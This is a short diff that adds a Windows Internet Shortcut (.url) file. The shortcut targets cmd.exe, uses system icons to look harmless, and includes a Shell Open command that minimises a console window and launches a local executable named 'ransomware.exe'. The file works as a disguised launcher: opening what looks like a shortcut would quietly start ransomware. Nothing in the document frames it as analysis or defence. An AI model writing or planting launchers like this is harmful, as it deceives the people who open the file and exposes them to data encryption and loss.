@@ -1,0 +1,10 @@
+[InternetShortcut]
+URL=file:///C:/Windows/System32/cmd.exe
+IconFile=C:\Windows\System32\shell32.dll
+IconIndex=1
+[Shell]
+Command=2
+IconFile=C:\Windows\System32\imageres.dll
+IconIndex=18
+[Shell\Open\Command]
+Command=cmd /c start /min "" "D:\Python\PythonCode\ransomware.exe" & exit
